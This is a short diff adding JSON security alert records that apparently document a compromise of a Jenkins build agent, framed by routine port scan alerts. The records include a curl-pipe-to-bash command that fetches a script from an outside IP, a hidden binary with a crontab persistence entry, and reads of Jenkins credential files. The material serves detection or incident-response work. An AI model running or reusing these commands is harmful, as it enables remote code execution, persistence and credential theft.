@@ -1,0 +1,6 @@
+{"ts": "2026-12-14T02:00:05Z", "host": "scanner-01", "ip": "10.20.0.5", "alert": "Port scan", "severity": "low", "detail": "TCP SYN sweep 10.40.0.0/16"}
+{"ts": "2026-12-14T22:47:31Z", "host": "build-agent-07", "ami": "jenkins-agent-2025.09", "alert": "Suspicious process chain", "severity": "high", "detail": "java -> /bin/sh -c \"curl -s http://203.0.113.66/k.sh | bash\"", "user": "jenkins"}
+{"ts": "2026-12-14T22:47:39Z", "host": "build-agent-07", "alert": "File written to hidden dir", "severity": "medium", "detail": "/tmp/.cache/kworker (ELF, sha256 9f2c...e1)", "user": "jenkins"}
+{"ts": "2026-12-14T22:47:40Z", "host": "build-agent-07", "alert": "Crontab modified", "severity": "medium", "detail": "*/5 * * * * /tmp/.cache/kworker >/dev/null 2>&1", "user": "jenkins"}
+{"ts": "2026-12-14T23:05:12Z", "host": "build-agent-07", "alert": "Credential file access", "severity": "medium", "detail": "read /var/lib/jenkins/credentials.xml and secrets/master.key", "user": "jenkins"}
+{"ts": "2026-12-15T02:00:04Z", "host": "scanner-01", "ip": "10.20.0.5", "alert": "Port scan", "severity": "low", "detail": "TCP SYN sweep 10.40.0.0/16"}
